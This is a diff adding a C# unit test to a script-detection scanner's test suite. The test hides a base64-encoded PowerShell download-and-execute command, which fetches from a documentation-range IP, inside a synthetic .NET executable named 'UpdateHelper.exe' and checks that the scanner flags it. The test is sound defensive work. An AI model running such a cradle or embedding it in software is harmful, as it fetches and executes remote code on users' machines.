@@ -147,6 +147,25 @@ public class ScriptDetectionTests
         Assert.Contains("Script.DownloadExecute", analysis.Assessment!.Codes);
     }
 
+    // A real #US entry: compressed byte length (0x81 0x01 for 257 bytes), UTF-16 text, then a terminal byte.
+    [Fact]
+    public void Inspect_DotNetProgramHostingPowerShell_ReadsUserStringWithLengthPrefix()
+    {
+        var script = "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/p')";
+        script += new string(' ', 96 - script.Length);
+        var encoded = Convert.ToBase64String(Encoding.UTF8.GetBytes(script));
+        Assert.Equal(128, encoded.Length);
+
+        var pe = new List<byte>(CreateDotNetPe("System.Management.Automation", "Write-Host ready"));
+        pe.AddRange(new byte[] { 0x81, 0x01 });
+        pe.AddRange(Encoding.Unicode.GetBytes(encoded));
+        pe.Add(0x00);
+
+        var analysis = InspectBytes("UpdateHelper.exe", pe.ToArray());
+
+        Assert.Contains("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
     private static FileAnalysis InspectText(string name, string content) => InspectBytes(name, Encoding.UTF8.GetBytes(content));
 
     private static FileAnalysis InspectBytes(string name, byte[] content, string? declaredFileName = null)
